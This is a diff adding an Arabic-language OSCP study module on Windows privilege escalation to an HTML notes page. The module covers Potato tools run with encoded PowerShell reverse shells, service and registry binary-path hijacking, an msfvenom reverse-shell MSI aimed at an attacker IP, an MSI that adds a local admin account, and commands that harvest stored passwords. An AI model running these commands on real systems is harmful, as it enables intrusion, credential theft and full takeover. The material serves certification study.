@@ -288,7 +288,235 @@
 
       <footer>
         <p>playbook نوري: <a href="https://nufe.app" target="_blank" rel="noopener">nufe.app</a></p>
-        <p style="color:var(--dim)">PEN-200 / OSCP study notes · الموديول 16 متاح حاليًا · باقي الموديولات قريبًا.</p>
+        <p style="color:var(--dim)">PEN-200 / OSCP study notes · الموديولان 16 و 17 متاحان · باقي الموديولات قريبًا.</p>
+      </footer>
+    </section>
+
+
+    <!-- ---------- MODULE 17 ---------- -->
+    <section class="section" id="m17">
+      <h1><span class="mnum">17 ·</span> Windows Privilege Escalation · تصعيد صلاحيات ويندوز</h1>
+      <p class="lead">خلاصة مركّزة: كيف ترفع صلاحيتك من مستخدم عادي إلى SYSTEM على ويندوز، بترتيب عملي يبدأ بالتعداد وينتهي بـKernel Exploits كحل أخير.</p>
+
+      <!-- 1 Enumeration -->
+      <h2 id="m17-enum">1 · Enumeration · التعداد</h2>
+      <p>أول خطوة بعد أي شِل: اعرف <strong>من أنت، وماذا تملك، وما إصدار النظام</strong>. بدون تعداد واضح تضيّع وقتًا على مسارات خاطئة.</p>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">whoami</span> <span class="tok-flag">/all</span>     <span class="tok-cmt"># المجموعات + الصلاحيات (SeImpersonate, SeBackup, ...)</span>
+<span class="tok-cmd">whoami</span> <span class="tok-flag">/priv</span>    <span class="tok-cmt"># الصلاحيات فقط — الأهم في البداية</span>
+<span class="tok-cmd">systeminfo</span>      <span class="tok-cmt"># الإصدار، الـbuild، والـhotfixes (لـkernel exploits)</span></code></pre></div>
+      <div class="box tip">
+        <span class="tag">لماذا whoami /priv؟</span>
+        يظهر ما تستطيع فعله. موارد مثل <span class="pill">LOLBAS</span><span class="pill">Priv2Admin</span><span class="pill">HackTricks Windows Privileges</span> توضّح كيف تستغل كل صلاحية.
+      </div>
+      <p>أدوات التعداد الآلي تختصر العمل:</p>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">winPEAS.exe</span>
+<span class="tok-cmd">powershell</span> <span class="tok-flag">-ep</span> bypass <span class="tok-flag">;</span> . .\PowerUp.ps1 <span class="tok-flag">;</span> <span class="tok-cmd">Invoke-AllChecks</span>
+<span class="tok-cmd">SharpUp.exe</span>
+<span class="tok-cmd">accesschk.exe</span> <span class="tok-flag">/accepteula</span> <span class="tok-flag">-uwcqv</span> *</code></pre></div>
+      <p>ابحث أيضًا عن بيانات محفوظة (انظر القسم 5).</p>
+
+      <!-- 2 Potato -->
+      <h2 id="m17-potato">2 · SeImpersonate / Potato family</h2>
+      <p>عائلة Potato تعمل إذا كانت <code>SeImpersonatePrivilege</code> أو <code>SeAssignPrimaryTokenPrivilege</code> مفعّلة. الفكرة: سرقة أو انتحال توكن SYSTEM.</p>
+      <div class="box tip">
+        <span class="tag">مرجع الـbuild</span>
+        <code>9600</code> = 2012R2 · <code>14393</code> = Server 2016 · <code>17763</code> = Server 2019
+      </div>
+      <div class="tablewrap"><table>
+        <thead><tr><th>الأداة</th><th>الشرط</th><th>العلم</th></tr></thead>
+        <tbody>
+          <tr><td><code>PrintSpoofer</code></td><td>build ≥ 14393 + spooler شغّال</td><td><code>-c</code></td></tr>
+          <tr><td><code>GodPotato</code></td><td>build ≥ 9600 + .NET 4.8</td><td><code>-cmd</code></td></tr>
+          <tr><td><code>JuicyPotato</code></td><td>build &lt; 17763</td><td><code>-p</code></td></tr>
+          <tr><td><code>RoguePotato</code></td><td>build ≥ 17763 (يحتاج socat على 135)</td><td><code>-e</code></td></tr>
+          <tr><td><code>SweetPotato</code></td><td>أي نسخة (تقنية تلقائية)</td><td><code>-p</code></td></tr>
+          <tr><td><code>EfsPotato</code></td><td>build ≥ 17763 (عمليًا من 2016+)</td><td>positional</td></tr>
+          <tr><td><code>HotPotato</code></td><td>قديم &lt; 2016</td><td><code>-cmd</code></td></tr>
+        </tbody>
+      </table></div>
+      <h3>قرار Server 2019 / 2022 (build ≥ 17763)</h3>
+      <ol>
+        <li><strong>PrintSpoofer أولًا</strong> إذا كانت خدمة Print Spooler شغّالة — أنظف وأسرع.</li>
+        <li><strong>GodPotato</strong> إذا الـspooler مقفّل (شائع على DC بعد PrintNightmare) وفيه .NET — الأكثر موثوقية من 2012R2 إلى 2022؛ ابدأ به إذا احتَرت.</li>
+        <li><strong>RoguePotato</strong> احتياطي؛ يحتاج redirector بـsocat على بورت 135 من كالي.</li>
+      </ol>
+      <div class="box warn">
+        <span class="tag">القرار ليس الـbuild وحده</span>
+        انظر أيضًا <strong>أي خدمة متاحة</strong> على الجهاز.
+      </div>
+      <p>أمثلة أوامر (payload الـPowerShell يُحوَّل إلى UTF-16LE base64 لـ<code>-enc</code>):</p>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmt"># PS reverse shell → UTF-16LE base64 لـ -enc (إلزامي)</span>
+<span class="tok-cmd">echo</span> <span class="tok-flag">-n</span> <span class="tok-str">"$PAYLOAD"</span> | <span class="tok-cmd">iconv</span> <span class="tok-flag">-f</span> ASCII <span class="tok-flag">-t</span> UTF-16LE | <span class="tok-cmd">base64</span> <span class="tok-flag">-w0</span>
+
+<span class="tok-cmd">PrintSpoofer64.exe</span> <span class="tok-flag">-c</span> <span class="tok-str">"powershell -enc &lt;b64&gt;"</span>
+<span class="tok-cmd">GodPotato.exe</span> <span class="tok-flag">-cmd</span> <span class="tok-str">"powershell -enc &lt;b64&gt;"</span>
+<span class="tok-cmd">juicypotato.exe</span> <span class="tok-flag">-l</span> 1337 <span class="tok-flag">-p</span> <span class="tok-str">"powershell -enc &lt;b64&gt;"</span> <span class="tok-flag">-t</span> * <span class="tok-flag">-c</span> {e60687f7-6437-4a17-b029-7ba39c8c69bc}
+<span class="tok-cmd">RoguePotato.exe</span> <span class="tok-flag">-r</span> 10.10.10.20 <span class="tok-flag">-e</span> <span class="tok-str">"powershell -enc &lt;b64&gt;"</span> <span class="tok-flag">-l</span> 9999
+<span class="tok-cmt"># Kali: socat TCP-LISTEN:135,fork,reuseaddr TCP:&lt;victim&gt;:9999 &amp;</span>
+<span class="tok-cmd">SweetPotato.exe</span> <span class="tok-flag">-p</span> <span class="tok-str">"powershell -enc &lt;b64&gt;"</span>
+<span class="tok-cmd">EfsPotato.exe</span> <span class="tok-str">"powershell -enc &lt;b64&gt;"</span></code></pre></div>
+
+      <!-- 3 Services -->
+      <h2 id="m17-svc">3 · Service Misconfigurations · سوء إعداد الخدمات</h2>
+      <p>خدمات ويندوز غالبًا تعمل بصلاحية <strong>SYSTEM</strong>. إذا سيطرت على أي جزء من الخدمة (الملف، المسار، أو الإعدادات)، تنفّذ كودًا كـSYSTEM. هذا أهم قسم بعد Potato في الـOSCP.</p>
+
+      <h3>3.1 Insecure Service Permissions</h3>
+      <p>إذا ملكت صلاحية تعديل إعداد الخدمة، غيّر الـbinary الذي تشغّله:</p>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmt"># افحص صلاحياتك على الخدمة — تريد SERVICE_CHANGE_CONFIG أو SERVICE_ALL_ACCESS</span>
+<span class="tok-cmd">accesschk.exe</span> <span class="tok-flag">/accepteula</span> <span class="tok-flag">-uwcqv</span> &lt;user&gt; &lt;ServiceName&gt;
+
+<span class="tok-cmd">sc</span> config &lt;ServiceName&gt; binPath= <span class="tok-str">"C:\Users\Public\rev.exe"</span>
+<span class="tok-cmd">sc</span> stop &lt;ServiceName&gt; &amp;&amp; <span class="tok-cmd">sc</span> start &lt;ServiceName&gt;</code></pre></div>
+
+      <h3>3.2 Unquoted Service Path</h3>
+      <p>إذا مسار الخدمة فيه مسافات وبدون علامات اقتباس، ويندوز يجرّب كل مقطع مقطوع + <code>.exe</code> بالترتيب:</p>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmt"># المسار: C:\Program Files\Vuln Service\bin\service.exe</span>
+<span class="tok-cmt"># 1) C:\Program.exe</span>
+<span class="tok-cmt"># 2) C:\Program Files\Vuln.exe   ← ضع الملف هنا إذا لديك write</span>
+<span class="tok-cmt"># 3) C:\Program Files\Vuln Service\bin\service.exe  (الأصلي)</span></code></pre></div>
+      <div class="box danger">
+        <span class="tag">قاعدة التسمية</span>
+        اسم الملف الخبيث = <strong>المقطع المقطوع + .exe</strong> (ليس اسم الخدمة)، ويجب أن تملك <strong>write</strong> على المجلد الذي يقع فيه هذا المرشّح.
+      </div>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">wmic</span> service get name,pathname,startmode | <span class="tok-cmd">findstr</span> <span class="tok-flag">/i</span> <span class="tok-str">"auto"</span> | <span class="tok-cmd">findstr</span> <span class="tok-flag">/i</span> <span class="tok-flag">/v</span> <span class="tok-str">"c:\windows\\"</span> | <span class="tok-cmd">findstr</span> <span class="tok-flag">/i</span> <span class="tok-flag">/v</span> <span class="tok-str">""""</span></code></pre></div>
+      <p>إعادة تشغيل الخدمة أفضل من إعادة الجهاز كاملًا:</p>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">sc</span> stop &lt;svc&gt; &amp;&amp; <span class="tok-cmd">sc</span> start &lt;svc&gt;
+<span class="tok-cmt"># احتياطي إذا لم تستطع إعادة الخدمة (يحتاج SeShutdownPrivilege):</span>
+<span class="tok-cmd">shutdown</span> <span class="tok-flag">/r</span> <span class="tok-flag">/t</span> 0</code></pre></div>
+
+      <h3>3.3 Weak Binary Permissions</h3>
+      <p>إعداد الخدمة سليم، لكنك تستطيع الكتابة فوق ملف الـexe نفسه ← استبدله بحمولة خبيثة.</p>
+
+      <h3>3.4 Weak Registry Permissions</h3>
+      <p>إذا ملكت write على مفتاح الخدمة في الريجستري، عدّل <code>ImagePath</code> مباشرة:</p>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">accesschk.exe</span> <span class="tok-flag">/accepteula</span> <span class="tok-flag">-uvwqk</span> HKLM\System\CurrentControlSet\Services\&lt;svc&gt;
+<span class="tok-cmd">reg</span> add <span class="tok-str">"HKLM\System\CurrentControlSet\Services\&lt;svc&gt;"</span> <span class="tok-flag">/v</span> ImagePath <span class="tok-flag">/t</span> REG_EXPAND_SZ <span class="tok-flag">/d</span> <span class="tok-str">"C:\Users\Public\rev.exe"</span> <span class="tok-flag">/f</span></code></pre></div>
+
+      <h3>3.5 DLL Hijacking</h3>
+      <p>إذا الخدمة تبحث عن DLL ولا تجده، أو تستطيع الكتابة في مجلد يأتي أولًا في ترتيب البحث ← ضع DLL خبيثًا بنفس الاسم. استخدم Procmon وابحث عن <code>NAME NOT FOUND</code>.</p>
+
+      <h3>3.6 أدوات الكشف ونصيحة الثبات</h3>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">accesschk.exe</span> <span class="tok-flag">/accepteula</span> <span class="tok-flag">-uwcqv</span> *          <span class="tok-cmt"># كل الخدمات التي تستطيع تعديلها</span>
+<span class="tok-cmd">powershell</span> <span class="tok-flag">-ep</span> bypass
+. .\PowerUp.ps1 ; <span class="tok-cmd">Invoke-AllChecks</span>
+<span class="tok-cmd">winPEAS.exe</span> ; <span class="tok-cmd">SharpUp.exe</span></code></pre></div>
+      <div class="box tip">
+        <span class="tag">ثبات الامتحان</span>
+        بعد حصولك على SYSTEM، أعد الخدمة إلى حالتها الأصلية إن استطعت، حتى لا تخرب الجهاز وتخسر نقاطًا.
+      </div>
+
+      <!-- 4 AlwaysInstallElevated -->
+      <h2 id="m17-aie">4 · AlwaysInstallElevated</h2>
+      <p>سوء إعداد في Group Policy يسمح لأي مستخدم بتثبيت حزمة <code>.msi</code> بصلاحية <strong>SYSTEM</strong>. الشرط الحاسم: المفتاحان معًا = <code>0x1</code> (HKCU <strong>و</strong> HKLM). إذا نقص أحدهما أو كان صفرًا، الاستغلال لا يعمل.</p>
+      <ul>
+        <li><strong>HKLM</strong> = Local Machine، إعداد على مستوى الجهاز كامل (كل المستخدمين).</li>
+        <li><strong>HKCU</strong> = Current User، إعداد للمستخدم الحالي فقط.</li>
+      </ul>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">reg</span> query HKCU\Software\Policies\Microsoft\Windows\Installer <span class="tok-flag">/v</span> AlwaysInstallElevated
+<span class="tok-cmd">reg</span> query HKLM\Software\Policies\Microsoft\Windows\Installer <span class="tok-flag">/v</span> AlwaysInstallElevated</code></pre></div>
+      <p>الاستغلال:</p>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmt"># على كالي: اصنع msi يشغّل reverse shell</span>
+<span class="tok-cmd">msfvenom</span> <span class="tok-flag">-p</span> windows/x64/shell_reverse_tcp LHOST=10.10.10.5 LPORT=443 <span class="tok-flag">-f</span> msi <span class="tok-flag">-o</span> evil.msi
+
+<span class="tok-cmt"># على الهدف بعد رفع الملف</span>
+<span class="tok-cmd">msiexec</span> <span class="tok-flag">/quiet</span> <span class="tok-flag">/qn</span> <span class="tok-flag">/i</span> C:\Users\Public\evil.msi</code></pre></div>
+      <p><code>/quiet /qn</code> = بدون واجهة، و<code>/i</code> = install. الـMSI ينفّذ كـSYSTEM.</p>
+      <h3>بدائل جانبية مفيدة</h3>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmt"># أضف أدمن محلي — أثبت أحيانًا إذا الشِل يموت</span>
+<span class="tok-cmd">msfvenom</span> <span class="tok-flag">-p</span> windows/adduser USER=hacker PASS=Pass123! <span class="tok-flag">-f</span> msi <span class="tok-flag">-o</span> add.msi
+
+<span class="tok-cmt"># PowerUp يصنع MSI تلقائيًا (مفيد إذا AV يحذف msfvenom)</span>
+<span class="tok-cmd">Write-UserAddMSI</span>    <span class="tok-cmt"># يُخرج UserAdd.msi — شغّله بـ msiexec</span></code></pre></div>
+      <div class="box tip">
+        <span class="tag">الكشف</span>
+        PowerUp يكشفه تلقائيًا عبر <code>Invoke-AllChecks</code> تحت <code>[*] Checking for AlwaysInstallElevated</code>.
+      </div>
+
+      <!-- 5 Stored Creds -->
+      <h2 id="m17-creds">5 · Stored Credentials &amp; Autologon</h2>
+      <p>قسم مربح: كثيرًا ما يعطيك باسووردًا جاهزًا بلا أي exploit.</p>
+
+      <h3>5.1 cmdkey / Credential Manager</h3>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">cmdkey</span> <span class="tok-flag">/list</span>        <span class="tok-cmt"># بيانات محفوظة؟</span>
+<span class="tok-cmt"># استخدمها بلا معرفة الباسورد:</span>
+<span class="tok-cmd">runas</span> <span class="tok-flag">/savecred</span> <span class="tok-flag">/user:</span>ADMIN <span class="tok-str">"C:\Users\Public\rev.exe"</span></code></pre></div>
+      <div class="box tip">
+        <span class="tag">نقطة يغفلها كثيرون</span>
+        <code>/savecred</code> يجعل <code>runas</code> يستخدم الـcredential المحفوظ في Credential Manager دون أن يسألك الباسورد — فتنفّذ بصلاحية Administrator وأنت لا تعرف كلمة المرور.
+      </div>
+
+      <h3>5.2 Autologon في الريجستري</h3>
+      <p><code>DefaultPassword</code> يظهر أحيانًا كنص واضح (plaintext):</p>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">reg</span> query <span class="tok-str">"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"</span> <span class="tok-flag">/v</span> DefaultPassword
+<span class="tok-cmd">reg</span> query <span class="tok-str">"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"</span> <span class="tok-flag">/v</span> DefaultUserName</code></pre></div>
+
+      <h3>5.3 Unattend / Sysprep</h3>
+      <p>باسورد التثبيت قد يكون base64 داخل الملفات:</p>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code>C:\Windows\Panther\Unattend.xml
+C:\Windows\Panther\Autounattend.xml
+C:\Windows\System32\sysprep\sysprep.inf
+<span class="tok-cmt"># الباسورد داخل &lt;Password&gt;&lt;Value&gt;...&lt;/Value&gt; — فك base64</span></code></pre></div>
+
+      <h3>5.4 PowerShell History</h3>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">type</span> %APPDATA%\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt</code></pre></div>
+
+      <h3>5.5 بحث عام وبيانات التطبيقات</h3>
+      <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">findstr</span> <span class="tok-flag">/si</span> password *.txt *.ini *.config *.xml
+<span class="tok-cmd">netsh</span> wlan show profile          <span class="tok-cmt"># بروفايلات WiFi + مفاتيحها</span></code></pre></div>
+      <p>ابحث أيضًا في المتصفحات وPuTTY وغيرها. <strong>winPEAS</strong> يخرج معظم هذا تلقائيًا.</p>
+
+      <!-- 6 Kernel -->
+      <h2 id="m17-kernel">6 · Kernel Exploits · حل أخير</h2>
+      <div class="box danger">
+        <span class="tag">آخر حل دائمًا</span>
+        استغلال الكيرنل قد يسبب <strong>BSOD / كراش</strong> للجهاز وتخسر نقاط الامتحان. جرّبه فقط بعد استنفاد الخدمات والبيانات وAlwaysInstallElevated.
+      </div>
+      <ol>
+        <li><strong>اجمع معلومات النظام والتحديثات:</strong>
+          <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmd">systeminfo</span>      <span class="tok-cmt"># اسم النسخة، الـbuild، و Hotfix(s)</span></code></pre></div>
+        </li>
+        <li><strong>طابقها مع exploit معروف:</strong>
+          <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmt"># Windows Exploit Suggester - Next Generation</span>
+<span class="tok-cmd">wesng</span>          <span class="tok-cmt"># يحلل مخرجات systeminfo ويخرج CVEs قابلة للاستغلال</span>
+<span class="tok-cmt"># أو Watson / windows-exploit-suggester.py</span></code></pre></div>
+        </li>
+        <li><strong>أمثلة مشهورة في الـOSCP:</strong>
+          <ul>
+            <li><strong>MS16-032</strong> (Secondary Logon)</li>
+            <li><strong>MS15-051</strong> (ClientCopyImage)</li>
+            <li><strong>MS10-015 / MS11-046</strong> للأنظمة القديمة</li>
+            <li><strong>PrintNightmare (CVE-2021-1675)</strong> للأحدث</li>
+          </ul>
+        </li>
+        <li><strong>نفّذ:</strong>
+          <div class="cmd"><button class="copy">نسخ</button><pre><code><span class="tok-cmt"># ارفع الـexploit المصرَّف وشغّله</span>
+C:\Users\Public\exploit.exe</code></pre></div>
+        </li>
+      </ol>
+      <div class="box warn">
+        <span class="tag">نصائح أمان</span>
+        طابق معمارية الـexploit (x86/x64)، وفضّل binary جاهزًا مصرَّفًا بدل التصريف على الهدف، ولا تشغّله إلا إذا فشلت الطرق النظيفة.
+      </div>
+
+      <h2 id="m17-exam">7 · خلاصة المسار</h2>
+      <div class="box tip">
+        <span class="tag">ترتيب عملي للامتحان</span>
+        تعداد → SeImpersonate/Potato → سوء إعداد الخدمات → AlwaysInstallElevated → بيانات محفوظة → Kernel (أخيرًا).
+      </div>
+      <div class="tablewrap"><table>
+        <thead><tr><th>عندك</th><th>الإجراء</th></tr></thead>
+        <tbody>
+          <tr><td><code>SeImpersonate</code> Enabled</td><td>PrintSpoofer / GodPotato حسب الـbuild والخدمة</td></tr>
+          <tr><td>خدمة قابلة للتعديل / unquoted</td><td><code>sc config</code> أو إسقاط exe بالمقطع المقطوع</td></tr>
+          <tr><td>AlwaysInstallElevated = 0x1 في المفتاحين</td><td><code>msfvenom -f msi</code> + <code>msiexec</code> (أو Write-UserAddMSI)</td></tr>
+          <tr><td><code>cmdkey /list</code> يعرض Admin</td><td><code>runas /savecred</code></td></tr>
+          <tr><td>لا شيء مما سبق</td><td><code>systeminfo</code> → wesng → kernel exploit بحذر</td></tr>
+        </tbody>
+      </table></div>
+
+      <footer>
+        <p>playbook نوري: <a href="https://nufe.app" target="_blank" rel="noopener">nufe.app</a></p>
+        <p style="color:var(--dim)">PEN-200 / OSCP study notes · الموديولان 16 و 17 متاحان · باقي الموديولات قريبًا.</p>
       </footer>
     </section>
 
@@ -297,7 +525,7 @@
       <div class="placeholder">
         <div class="big">{ · · · }</div>
         <h2 id="ph-title">قريبًا</h2>
-        <p>لم نضف هذا الموديول بعد. المتاح حاليًا هو الموديول 16 فقط.</p>
+        <p>لم نضف هذا الموديول بعد. المتاح حاليًا: الموديولان 16 و 17.</p>
       </div>
     </section>
 
@@ -326,18 +554,31 @@
     ["m16-windows","هجمات ويندوز و Pass-the-Hash"],
     ["m16-exam","نقاط الامتحان والخلاصة"]
   ];
+  var M17_SUBS=[
+    ["m17-enum","Enumeration · التعداد"],
+    ["m17-potato","SeImpersonate / Potato"],
+    ["m17-svc","Service Misconfigurations"],
+    ["m17-aie","AlwaysInstallElevated"],
+    ["m17-creds","Stored Credentials & Autologon"],
+    ["m17-kernel","Kernel Exploits"],
+    ["m17-exam","خلاصة المسار"]
+  ];
+  var FILLED={16:M16_SUBS,17:M17_SUBS};
 
   var nav=document.getElementById('navlist');
   MODULES.forEach(function(name,i){
     var n=i+1;
     var li=document.createElement('li');
-    if(n===16){
+    if(FILLED[n]){
       var a=document.createElement('a');
-      a.href="#m16"; a.className="active"; a.dataset.target="m16";
-      a.innerHTML='<span class="num">16</span><span>'+name+'</span>';
+      a.href="#m"+n; a.dataset.target="m"+n;
+      if(n===16) a.className="active";
+      var pad=(n<10?'0':'')+n;
+      a.innerHTML='<span class="num">'+pad+'</span><span>'+name+'</span>';
       li.appendChild(a);
       var sub=document.createElement('ul'); sub.className="subnav";
-      M16_SUBS.forEach(function(s){
+      if(n!==16) sub.style.display='none';
+      FILLED[n].forEach(function(s){
         var sl=document.createElement('li');
         sl.innerHTML='<a href="#'+s[0]+'">'+s[1]+'</a>';
         sub.appendChild(sl);
@@ -352,7 +593,39 @@
     nav.appendChild(li);
   });
 
-  // copy buttons
+  function showModule(id){
+    document.querySelectorAll('.section').forEach(function(s){s.classList.remove('active');});
+    var sec=document.getElementById(id);
+    if(sec) sec.classList.add('active');
+    else document.getElementById('placeholder').classList.add('active');
+    document.querySelectorAll('#navlist > li > a').forEach(function(a){
+      a.classList.toggle('active', a.dataset.target===id);
+      var sub=a.parentElement.querySelector('.subnav');
+      if(sub) sub.style.display=(a.dataset.target===id)?'':'none';
+    });
+    bindSubnavClose();
+    bindScrollHighlight(id);
+    if(window.innerWidth<=860){
+      document.getElementById('sidebar').classList.remove('open');
+      document.getElementById('overlay').classList.remove('show');
+    }
+  }
+
+  document.querySelectorAll('#navlist > li > a').forEach(function(a){
+    a.addEventListener('click',function(e){
+      e.preventDefault();
+      showModule(a.dataset.target);
+      history.replaceState(null,'','#'+a.dataset.target);
+      window.scrollTo(0,0);
+    });
+  });
+
+  (function(){
+    var h=(location.hash||'#m16').slice(1);
+    if(h.indexOf('m17')===0){ showModule('m17'); if(h!=='m17'){ var el=document.getElementById(h); if(el) setTimeout(function(){el.scrollIntoView();},50);} }
+    else if(h.indexOf('m16')===0){ showModule('m16'); if(h!=='m16'){ var el=document.getElementById(h); if(el) setTimeout(function(){el.scrollIntoView();},50);} }
+  })();
+
   document.querySelectorAll('.cmd .copy').forEach(function(btn){
     btn.addEventListener('click',function(){
       var code=btn.parentElement.querySelector('code').innerText;
@@ -373,24 +646,37 @@
     document.getElementById('overlay').classList.toggle('show');
   }
   window.toggleNav=toggleNav;
-  // close mobile nav on sub-link click
-  document.querySelectorAll('.subnav a').forEach(function(a){
-    a.addEventListener('click',function(){
-      if(window.innerWidth<=860){
-        document.getElementById('sidebar').classList.remove('open');
-        document.getElementById('overlay').classList.remove('show');
-      }
-    });
-  });
 
-  // highlight active subsection on scroll
-  var heads=M16_SUBS.map(function(s){return document.getElementById(s[0]);});
-  var sublinks=document.querySelectorAll('.subnav a');
-  window.addEventListener('scroll',function(){
-    var pos=window.scrollY+120,cur=0;
-    heads.forEach(function(h,i){if(h&&h.offsetTop<=pos)cur=i;});
-    sublinks.forEach(function(l,i){l.style.color=(i===cur)?'var(--accent)':'';});
-  });
+  function bindSubnavClose(){
+    document.querySelectorAll('.subnav a').forEach(function(a){
+      a.onclick=function(){
+        if(window.innerWidth<=860){
+          document.getElementById('sidebar').classList.remove('open');
+          document.getElementById('overlay').classList.remove('show');
+        }
+      };
+    });
+  }
+  bindSubnavClose();
+
+  var scrollHandler=null;
+  function bindScrollHighlight(modId){
+    if(scrollHandler) window.removeEventListener('scroll',scrollHandler);
+    var n=parseInt(modId.replace('m',''),10);
+    var subs=FILLED[n]||[];
+    var heads=subs.map(function(s){return document.getElementById(s[0]);});
+    var visible=[];
+    document.querySelectorAll('.subnav').forEach(function(ul){
+      if(ul.style.display!=='none') ul.querySelectorAll('a').forEach(function(a){visible.push(a);});
+    });
+    scrollHandler=function(){
+      var pos=window.scrollY+120,cur=0;
+      heads.forEach(function(h,i){if(h&&h.offsetTop<=pos)cur=i;});
+      visible.forEach(function(l,i){l.style.color=(i===cur)?'var(--accent)':'';});
+    };
+    window.addEventListener('scroll',scrollHandler);
+  }
+  bindScrollHighlight('m16');
 </script>
 </body>
 </html>
